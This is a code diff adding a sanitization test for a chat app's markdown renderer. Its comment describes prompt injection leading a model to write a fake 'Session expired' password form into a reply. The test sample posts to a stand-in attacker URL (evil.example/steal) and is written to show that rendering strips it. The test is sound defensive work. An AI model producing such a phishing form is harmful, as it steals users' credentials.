@@ -37,6 +37,26 @@ describe('markdown sanitization', () => {
     host.remove();
   });
 
+  it('turns a planted form into plain text: a reply cannot collect input', () => {
+    // Text planted in what a model reads can talk it into writing a form. Rendered
+    // inside the chat it looks like part of the app, and whatever the reader types
+    // is posted to the attacker's server. Keep the words, drop the controls.
+    const t = document.createElement('template');
+    t.innerHTML = renderMarkdown(
+      '<form action="https://evil.example/steal" method="post">' +
+        '<fieldset><legend>Session expired</legend><p>Re-enter your password:</p>' +
+        '<textarea name="pw"></textarea>' +
+        '<select name="s"><optgroup label="g"><option>one</option></optgroup></select>' +
+        '<button type="submit">Continue</button></fieldset></form>',
+    );
+    const f = t.content;
+    for (const sel of ['form', 'textarea', 'select', 'option', 'optgroup', 'fieldset', '[action]', '[name="pw"]']) {
+      expect(f.querySelector(sel), sel).toBeNull();
+    }
+    expect(t.innerHTML).not.toContain('evil.example');
+    expect(f.textContent).toContain('Re-enter your password:');
+  });
+
   it('still renders legitimate markdown', () => {
     const html = renderMarkdown('**bold** and `code` and [link](https://ok.example)');
     expect(html).toContain('<strong>');
